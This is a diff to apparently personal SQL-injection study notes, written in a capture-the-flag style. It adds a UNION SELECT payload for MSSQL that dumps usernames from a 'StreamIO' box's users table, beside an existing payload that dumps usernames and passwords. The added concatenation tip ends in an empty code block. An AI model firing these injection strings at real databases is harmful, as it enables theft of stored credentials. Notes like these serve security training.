@@ -106,6 +106,17 @@ Assume the above query showed us that 2 column, username and password, is inside
 cn' UNION select 1, username, password, 4 from dev.credentials-- -
 ```
 
+Alternatively, for MSSQL , if the dbo schema is available, we can conveniently dump specific DB's table information with the following syntax:
+```
+select columnname from dbname.dbo.tablename;
+#Example in StreamIO box, where the queue got combined within a 6 column union select payload:
+10' union select 1,username,3,4,5,6 from STREAMIO.dbo.users -- -
+```
+
+Aside from above, we can also concatenate different column into 1 column, this technique becomes very useful if we encounter case where amongst all of the unioned column, only 1 got displayed back, 
+```
+
+```
 Reading Files:
 
 To read files in MySQL, one would need FILE Privilege in order to do so, below is how to gather data to determine if one have enough privilege in doing so:
